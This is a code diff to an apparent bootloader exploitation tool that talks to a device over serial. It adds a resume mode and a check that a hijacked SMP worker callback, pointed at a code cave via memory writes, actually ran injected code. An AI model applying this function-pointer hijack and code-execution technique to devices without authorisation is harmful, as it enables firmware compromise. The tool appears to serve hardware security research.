@@ -829,10 +829,17 @@ SMP_GETTER_SLOT = 0xF4F00690  # v3 SMP worker job getter (0xf4864b4c)
 SMP_MARKER_ADDR = 0xF4F00400
 
 
-def action_smp_hook(port, trace=False):
+def action_smp_hook(port, trace=False, resume=False):
     """Strategy C probe: hijack the v3 SMP worker callback and verify execution."""
-    session = Session(port, trace)
-    session.handshake()
+    if resume:
+        session = Session.__new__(Session)
+        session.d = SerialDev(port)
+        session.trace = trace
+        session.scratch = (8, 0x64)
+        session.invoke = session.scratch
+    else:
+        session = Session(port, trace)
+        session.handshake()
     wrapper = payloads.asm(payloads.smp_marker_wrapper(SMP_MARKER_ADDR))
     print(f"[smp] wrapper ({len(wrapper)} bytes): {wrapper.hex(' ')}", flush=True)
     session.enter_compressed()
@@ -844,7 +851,25 @@ def action_smp_hook(port, trace=False):
     # one more big transfer exercises the SMP job path with the hook active
     session.write_mem(cursor - 8, SMP_GETTER_SLOT, struct.pack("<Q", CODE_CAVE))
     print("[smp] trigger transfer completed", flush=True)
-    return 0
+    # The handshake is one-shot per boot, so the marker must be read in this
+    # same session (a fresh `read` process cannot handshake again).
+    try:
+        data = session.read_mem(SMP_MARKER_ADDR, 0x20)
+    except Exception as exc:
+        print(f"[smp] marker read failed: {type(exc).__name__}: {exc}",
+              flush=True)
+        return 1
+    marker, _pad, sctlr, daif, currentel = struct.unpack("<IIQQQ", data[:0x20])
+    print(f"[smp] marker@{SMP_MARKER_ADDR:#x} = {marker:#010x}", flush=True)
+    print(f"[smp] sctlr_el1={sctlr:#x} daif={daif:#x} "
+          f"currentel={currentel:#x}", flush=True)
+    if marker == 0x1337C0DE:
+        print("[smp] PASS - Strategy C: code ran in the SMP worker context "
+              "(MMU bit0 of sctlr_el1 should be 1)", flush=True)
+        return 0
+    print("[smp] marker not set - hook was not executed by the transfer",
+          flush=True)
+    return 1
 
 
 def action_install_hook(port, trace=False):
@@ -1054,7 +1079,9 @@ def main():
         dw.add_argument("length", type=lambda v: int(v, 0))
     sub.add_parser("prime")
     sub.add_parser("install-hook")
-    sub.add_parser("smp-hook")
+    smp = sub.add_parser("smp-hook")
+    smp.add_argument("--resume", action="store_true",
+                     help="attach to a live session without ODIN/LOKE")
     sub.add_parser("slot-names")
     sub.add_parser("patch-registration")
     otp_state = sub.add_parser("otp-state")
@@ -1108,7 +1135,7 @@ def main():
         if args.cmd == "install-hook":
             return action_install_hook(args.port, args.trace)
         if args.cmd == "smp-hook":
-            return action_smp_hook(args.port, args.trace)
+            return action_smp_hook(args.port, args.trace, args.resume)
         if args.cmd == "slot-names":
             return action_slot_names(args.port, args.trace)
         if args.cmd == "patch-registration":
